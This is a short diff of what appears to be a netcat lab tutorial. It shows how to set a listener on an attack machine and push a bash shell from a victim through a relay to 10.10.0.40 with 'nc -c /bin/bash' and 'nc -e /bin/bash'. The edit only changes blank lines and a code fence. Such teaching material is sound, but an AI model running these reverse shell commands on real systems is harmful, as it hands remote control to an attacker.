@@ -846,6 +846,7 @@ In this scenario, we want to obtain shell access to the victim machine. We can u
 ```
 $ nc -lvp 9999
 ```
+
 - Now establish the client connection from the victim machine (in this example, the victim machine is BH1) using the -e command to pass shell acccess.
   - The below command creates the final connection to BH1 at IP 172.16.82.106 on port 9999 (passing through the relay and on to the IH).
   - The -e switch is used to pass the bash shell or to run a script.
@@ -853,7 +854,7 @@ $ nc -lvp 9999
   - Depending on linux OS, some netcat installations may not have one or either of these options available.
 ```
 $ nc -c /bin/bash 10.10.0.40 9999
-```
+
 $ nc -e /bin/bash 10.10.0.40 9999
 ```
 - Last, we can now return to the listener established on the IH and run commands from the attack machine that will be executed on the victim.
